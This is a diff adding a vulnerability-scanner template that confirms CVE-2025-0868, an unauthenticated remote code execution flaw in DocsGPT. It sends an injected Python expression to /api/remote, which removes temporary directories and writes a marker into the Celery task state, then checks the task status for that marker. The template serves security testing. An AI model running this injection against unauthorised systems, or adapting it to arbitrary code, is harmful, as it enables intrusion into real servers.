@@ -1,0 +1,217 @@
+# CVE-2025-0868, exploitation proof. Checked on real 0.8.1, 0.10.0 and 0.12.0 instances (Flask + Celery worker).
+# The expression stores a product as the state of its own background task, then raises celery's Ignore so the
+# state is kept; it first removes the empty working directory the job made.
+uid: a1fce59c-ddf5-4fbe-8b06-ebf95adfaf0b
+name: "DocsGPT remote code execution through /api/remote"
+description: |
+  Proves that DocsGPT evaluates the data sent to /api/remote as Python code. It runs only when destructive checks are
+  allowed, because it starts a background job on the target.
+
+  It acts only on an API recognised as an affected release (0.8.1 to 0.12.0). It submits one Reddit source whose data is
+  a Python expression that multiplies two random numbers, removes the empty working directory created for that job and
+  stores the product as the job status. The finding is confirmed when the job status returns the product. No system
+  command is run, no source is indexed and no existing data is touched; only the job result stays until it expires.
+cves: [CVE-2025-0868]
+severity: critical
+category: rce
+confidence_base: 0.30
+tags: [docsgpt, python, rce, intrusive, destructive]
+services: [http, https]
+ports: [7091]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://nvd.nist.gov/vuln/detail/CVE-2025-0868"
+  - "https://cert.pl/en/posts/2025/02/CVE-2025-0868/"
+
+steps:
+  - id: init-remote
+    action: set_var
+    var_name: remote
+    var_value: {status: 0, body: "", headers: {}}
+
+  - id: get-remote
+    action: http_request
+    method: GET
+    path: "/api/remote"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: remote
+
+  - id: init-delkey
+    action: set_var
+    var_name: delkey
+    var_value: {status: 0, body: "", headers: {}}
+
+  - id: get-delkey
+    action: http_request
+    method: GET
+    path: "/api/delete_api_key"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: 'remote.status == 405'
+    store_as: delkey
+
+  - id: init-tool
+    action: set_var
+    var_name: tool
+    var_value: {status: 0, body: "", headers: {}}
+
+  - id: get-tool
+    action: http_request
+    method: GET
+    path: "/api/create_tool"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: 'delkey.status == 405'
+    store_as: tool
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: "", headers: {}}
+
+  - id: get-ctl
+    action: http_request
+    method: GET
+    path: "/api/noctis-{{oob_token}}"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: 'tool.status == 404'
+    store_as: ctl
+
+  - id: init-root
+    action: set_var
+    var_name: root
+    var_value: {status: 0, body: "", headers: {}}
+
+  - id: get-root
+    action: http_request
+    method: GET
+    path: "/"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: 'ctl.status == 404'
+    store_as: root
+
+  - id: gate
+    action: script
+    store_as: affected
+    code: |
+      let body = if type_of(root.body) == "string" { root.body } else { "" };
+      let loc = if "location" in root.headers { root.headers["location"] } else { "" };
+      // DocsGPT greets remote clients on "/" (local ones are sent to the web client), or serves its Swagger page there.
+      let is_dg = body.contains("Welcome to DocsGPT Backend!") || body.contains("<title>DocsGPT API</title>") || loc.starts_with("http://localhost:5173");
+      // /api/delete_api_key exists from 0.8.1, /api/create_tool from 0.13.0.
+      is_dg && remote.status == 405 && delkey.status == 405 && tool.status == 404 && ctl.status == 404
+
+  - id: payload
+    action: script
+    store_as: pl
+    code: |
+      let a = rand_int(10000, 99999);
+      let b = rand_int(10000, 99999);
+      let user = "noctis" + rand_hex(6);
+      let name = "n" + rand_hex(6);
+      let q = "'";
+      let dir = "temp/" + user;
+      let code = "__import__('os').rmdir(" + q + dir + "/" + name + q + ") or __import__('os').rmdir(" + q + dir + q + ")"
+        + " or __import__('celery').current_task.update_state(state='NOCTIS', meta={'noctis': " + a + "*" + b + "})"
+        + " or (_ for _ in ()).throw(__import__('celery').exceptions.Ignore())";
+      #{ marker: "" + (a * b), form: "user=" + user + "&source=reddit&name=" + name + "&data=" + url_encode(code) }
+
+  - id: init-job
+    action: set_var
+    var_name: job
+    var_value: {status: 0, body: ""}
+
+  - id: submit
+    action: http_request
+    method: POST
+    path: "/api/remote"
+    port: "{{port}}"
+    tls_insecure: true
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "{{pl.form}}"
+    timeout_secs: 15
+    condition: "affected"
+    store_as: job
+
+  - id: task-id
+    action: script
+    store_as: tid
+    code: |
+      let m = eregmatch("\"task_id\"\\s*:\\s*\"([0-9a-f-]{36})\"", job.body);
+      if job.status == 200 && type_of(m) == "array" && m.len() > 1 { m[1] } else { "" }
+
+  - id: init-st1
+    action: set_var
+    var_name: st1
+    var_value: {status: 0, body: ""}
+
+  - id: wait1
+    action: sleep
+    duration_ms: 3000
+    condition: 'tid != ""'
+
+  - id: status1
+    action: http_request
+    method: GET
+    path: "/api/task_status?task_id={{tid}}"
+    port: "{{port}}"
+    tls_insecure: true
+    timeout_secs: 10
+    condition: 'tid != ""'
+    store_as: st1
+
+  - id: init-st2
+    action: set_var
+    var_name: st2
+    var_value: {status: 0, body: ""}
+
+  - id: wait2
+    action: sleep
+    duration_ms: 12000
+    condition: 'tid != "" && !st1.body.contains(pl.marker)'
+
+  - id: status2
+    action: http_request
+    method: GET
+    path: "/api/task_status?task_id={{tid}}"
+    port: "{{port}}"
+    tls_insecure: true
+    timeout_secs: 10
+    condition: 'tid != "" && !st1.body.contains(pl.marker)'
+    store_as: st2
+
+  - id: result
+    action: script
+    store_as: proof
+    code: |
+      let b = if st1.body.contains(pl.marker) { st1.body } else { st2.body };
+      #{ ok: tid != "" && b.contains("NOCTIS") && b.contains(pl.marker), body: b }
+
+  - id: report
+    action: match
+    source: proof.body
+    pattern: "NOCTIS"
+    condition: "proof.ok"
+    on_match:
+      finding:
+        title: "DocsGPT remote code execution through /api/remote (CVE-2025-0868)"
+        description: "A Python expression sent to /api/remote without authentication was executed by the DocsGPT worker."
+        remediation: "Upgrade DocsGPT to 0.13.0 or later and do not expose its API to untrusted networks."
+        confidence_delta: 0.65
+        qod: 97
+        evidence: "job status returned the computed product {{pl.marker}}"
